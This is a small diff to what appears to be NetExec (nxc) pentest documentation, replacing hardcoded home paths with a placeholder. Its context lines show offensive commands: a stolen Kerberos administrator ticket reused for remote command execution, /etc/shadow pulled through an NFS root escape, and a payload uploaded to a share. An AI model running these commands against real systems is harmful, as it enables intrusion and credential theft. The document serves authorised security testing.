@@ -142,7 +142,7 @@ Multi-domain environments: put `DOMAIN1\user` / `DOMAIN2\user` lines in the `-u`
 nxc smb dc01.corp.local -u bonclay -p October2022 -k
 
 # existing ticket
-export KRB5CCNAME=/home/kali/administrator.ccache
+export KRB5CCNAME=<WORKDIR>/administrator.ccache
 nxc smb dc01.corp.local --use-kcache
 nxc smb dc01.corp.local --use-kcache -x whoami
 
@@ -716,7 +716,7 @@ nxc nfs <target> --share '/var/nfs/general' --ls '/'
 nxc nfs <target> --ls '/'                          # no --share: uses the root escape
 nxc nfs <target> --share /export/ --get-file secret.txt secret.txt
 nxc nfs <target> --get-file /etc/shadow shadow
-nxc nfs <target> --put-file payload.sh /home/user/
+nxc nfs <target> --put-file payload.sh <WORKDIR>/
 nxc nfs <target> --chmod ...                       # uploads default to 777
 ```
 
